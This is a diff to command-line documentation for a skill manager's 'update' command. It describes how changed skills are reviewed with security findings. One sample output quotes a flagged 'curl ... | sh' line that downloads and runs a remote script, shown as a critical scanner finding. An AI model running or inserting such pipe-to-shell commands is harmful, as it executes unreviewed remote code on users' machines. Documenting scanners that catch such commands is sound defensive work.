@@ -240,7 +240,7 @@ Link entries install to the agents recorded in the entry. A link entry without r
 ## `update`
 
 ```text
-nik update [...skills] [-g|-p] [-a] [--source <coordinate>] [-y] [--dangerous-skip-critical-approval] [--report <file>] [--min-release-age <days>]
+nik update [...skills] [-g|-p] [-a] [--source <coordinate>] [-y] [--dangerous-skip-critical-approval] [--verbose] [--report <file>] [--min-release-age <days>]
 nik update --check [-g|-p] [--json]
 ```
 
@@ -251,8 +251,28 @@ nik update --check [-g|-p] [--json]
 - `--all` and `--source` leave out a changed skill whose upstream revision is younger than the [cooldown](#cooldown). The picker lists it unselected.
 - `--source <coordinate>` selects the skills from one source as `--all` selects them from the scope. It leaves out pinned skills. `update` checks only that source upstream. The coordinate is `owner/repo`, a Git URL, or a local path. A local path selects every recorded skill in that directory or below it. `--source local` selects every local source. To select a directory named `local`, pass `./local`. `--all` with `--source` selects the same skills as `--source` alone.
 - `--source` exits `2` when you pass it twice, pass it with skill names, or give it a coordinate with a skill segment, a forge URL path, or `@ref`. A source with no recorded skills exits `1`.
-- Every update candidate goes through the same selection and confirmation. A skill whose revision moved without file changes shows `no file changes` instead of a diff and skips the review gate.
-- A changed skill shows a diff stat. The full diff is in `Read files…` at the review questions. See [security-scan.md](security-scan.md#reading-files).
+- Every update candidate goes through the same selection and confirmation. Skills whose revision moved without file changes skip the review and fold into one line that names them, as in `No file changes: bravo, charlie`.
+- Each changed skill is one block: its name and revision range, its diff stat, its findings, then its question when it needs one. A skill with no warn or critical finding prints its range and diff stat, with no question. Skills with warn findings come before skills with critical findings, so the worst skill is reviewed last. The forms are in [security-scan.md](security-scan.md#review).
+
+  ```text
+  hotel: v1.0.0 → v1.1.0, no findings
+   SKILL.md | 2 +-
+   1 file changed, 1 insertion(+), 1 deletion(-)
+
+  india: v1.0.0 → v1.1.0
+   SKILL.md         | 2 +-
+   scripts/setup.sh | 2 ++
+   2 files changed, 3 insertions(+), 1 deletion(-)
+
+  1 critical finding
+    curl-pipe-shell: runs downloaded code
+      scripts/setup.sh:2  curl -fsSL https://example.com/install.sh | sh
+  india has 1 critical finding. Update it?
+  ```
+
+- A critical question offers `Keep the installed version` (the default), `Update anyway`, and `Read files…`. A warn question, such as `Update delta with 2 warn findings?`, offers `Yes` (the default), `No`, and `Read files…`.
+- The review lists no files. `Read files…` shows the full diff and every file, and `--verbose` lists every file and every `info` finding of each changed skill. See [security-scan.md](security-scan.md#reading-files).
+- A plan sits above the one write confirmation: how many skills to update and the scope, the skills with warn or critical findings, and the skills not updated with the reason, as in `7 skills to update (project)` and `1 not updated: india (declined)`. The confirmation asks `Update 7 skills?`. With `--yes` there is no confirmation and no plan.
 - Candidates left unselected in the picker are reported as still having an update available. Named skills leave the others unmentioned, and when every named skill is current the run ends with `<name> is up to date.`
 - A pinned tag or branch that now resolves to a different commit is reported and never updated automatically.
 - A named skill fails when its source no longer has it, its source is unreachable, or its pinned ref was rewritten. `update` reports it, updates the rest, and exits `1`. With `--all` or `--source` and no names, a failed skill that is not pinned also exits `1`. When a local source no longer has the skill, the message names `nik remove`.
@@ -637,7 +657,7 @@ An unknown shell exits `2`.
 | `-a`, `--all` | `add`, `adopt`, `update`, `remove`, `disable`, `enable` | Select every skill. `disable` selects enabled skills and `enable` selects disabled skills. It does not confirm or approve anything. |
 | `-y`, `--yes` | `add`, `adopt`, `install`, `update`, `remove`, `disable`, `enable`, `prune` | Accept ordinary confirmations and defaults. It cannot approve critical findings, or warn findings under `policy.denyWarn`. |
 | `--dangerous-skip-critical-approval` | `add`, `adopt`, `update` | Skip approval for critical findings. Dangerous. Findings remain visible. |
-| `--verbose` | `add`, `adopt`, `audit` | List every file and every `info` finding of each skill in the review. In `audit`, print every skill and every `info` finding. It has no short form: `-v` is `--version`. |
+| `--verbose` | `add`, `adopt`, `update`, `audit` | List every file and every `info` finding of each skill in the review. In `update`, list them for each changed skill. In `audit`, print every skill and every `info` finding. It has no short form: `-v` is `--version`. |
 | `--copy` | `add` | Write directories instead of links. |
 | `--path <directory>` | `add` | With `--copy`, write named skill directories below a project destination root. |
 | `--check` | `update` | Only show which skills have updates. Install and record nothing, and never ask. |
